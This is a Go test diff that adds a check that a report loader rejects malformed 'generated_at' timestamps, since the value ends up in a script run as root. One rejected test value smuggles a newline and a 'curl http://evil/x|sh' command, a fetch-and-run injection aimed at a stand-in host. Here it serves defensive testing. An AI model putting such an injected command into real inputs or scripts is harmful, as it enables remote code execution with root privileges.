@@ -143,3 +143,22 @@ func TestLoadReportRejects(t *testing.T) {
 		t.Error("garbage accepted")
 	}
 }
+
+// generated_at is copied into the selection and into a comment of a script that runs as root.
+func TestLoadReportRefusesATimeThatIsNotATime(t *testing.T) {
+	dir := t.TempDir()
+	for _, v := range []string{"2026-01-01T00:00:00Z\ncurl http://evil/x|sh\n#", "t", "", "2026-01-01 00:00:00", "2026-01-01T00:00:00Z "} {
+		b, _ := json.Marshal(map[string]any{"schema_version": report.SchemaVersion, "generated_at": v})
+		p := filepath.Join(dir, "r.json")
+		os.WriteFile(p, b, 0o600)
+		if _, err := LoadReport(p); err == nil {
+			t.Errorf("generated_at %q accepted", v)
+		}
+	}
+	b, _ := json.Marshal(map[string]any{"schema_version": report.SchemaVersion, "generated_at": "2026-01-01T00:00:00Z"})
+	p := filepath.Join(dir, "ok.json")
+	os.WriteFile(p, b, 0o600)
+	if _, err := LoadReport(p); err != nil {
+		t.Errorf("a real time was refused: %v", err)
+	}
+}
